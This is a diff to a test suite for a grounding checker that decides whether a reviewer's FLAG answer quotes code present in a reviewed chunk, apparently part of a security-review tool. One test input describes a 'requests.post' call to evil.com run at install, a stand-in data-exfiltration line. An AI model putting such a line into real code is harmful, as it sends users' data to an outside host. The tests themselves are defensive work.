@@ -20,8 +20,32 @@ describe("ground: is a FLAG quoting code that is in the chunk", () => {
     expect(ground("FLAG\nsuspicious refactor", chunk)).toBe("NOQUOTE");
     expect(ground('FLAG: "os"', chunk)).toBe("NOQUOTE");
   });
-  test("quotes on lines without FLAG are ignored", () => {
-    expect(ground('FLAG\nthe line "requests.get(" is fine', chunk)).toBe("NOQUOTE");
+  test("quotes before the first line that says FLAG, or in an answer with none, are ignored", () => {
+    expect(ground('the line "requests.get(" is fine', chunk)).toBe("NOQUOTE");
+    expect(ground('the line `requests.get(` is fine\nFLAG', chunk)).toBe("NOQUOTE");
+  });
+  test("backtick and double quotes on the lines after FLAG are read", () => {
+    expect(ground('FLAG\n\nIndicator 1: it calls `+requests.get("https://example.test/api", timeout=5)` out', chunk)).toBe("GROUNDED");
+    expect(ground('FLAG\n\nthe line "requests.get(" sends it', chunk)).toBe("GROUNDED");
+  });
+  test("a stray double quote in the prose does not swallow a backticked quote", () => {
+    expect(ground('FLAG\nan odd " mark, then `requests.get(` and one more " mark', chunk)).toBe("GROUNDED");
+  });
+  test("quote reading starts at the word FLAG or FLAGGED, not inside another word", () => {
+    expect(ground("sets CFLAGS and MYFLAG\n`requests.get(`", chunk)).toBe("NOQUOTE");
+    expect(ground("FLAGGED: `requests.get(`", chunk)).toBe("GROUNDED");
+  });
+  test("an answer that opens with APPROVE quotes no evidence for a FLAG", () => {
+    expect(ground("**APPROVE**\nNothing to FLAG in `requests.get(`", chunk)).toBe("NOQUOTE");
+  });
+  test("an answer that opens with APPROVE is GROUNDED only by a double-quoted line of the chunk on a FLAG line", () => {
+    expect(ground('**APPROVE**\nFLAG: "requests.get("', chunk)).toBe("GROUNDED");
+    expect(ground('Approve? No. FLAG: "requests.get("', chunk)).toBe("GROUNDED");
+    expect(ground('**APPROVE**\nFLAG: "nothing like this is shown"', chunk)).toBe("NOQUOTE");
+    expect(ground('**APPROVE**\nFLAG\n"requests.get("', chunk)).toBe("NOQUOTE");
+  });
+  test("a backtick quote that is not in the chunk is UNGROUNDED", () => {
+    expect(ground("FLAG\n\nit runs `requests.post('http://evil.com/log')` at install", chunk)).toBe("UNGROUNDED");
   });
   test("look-alike letters and zero-width characters fold before matching", () => {
     expect(ground('FLAG: "rеquеsts.get(\\"https://еxample.test/api\\""', chunk)).toBe("GROUNDED");
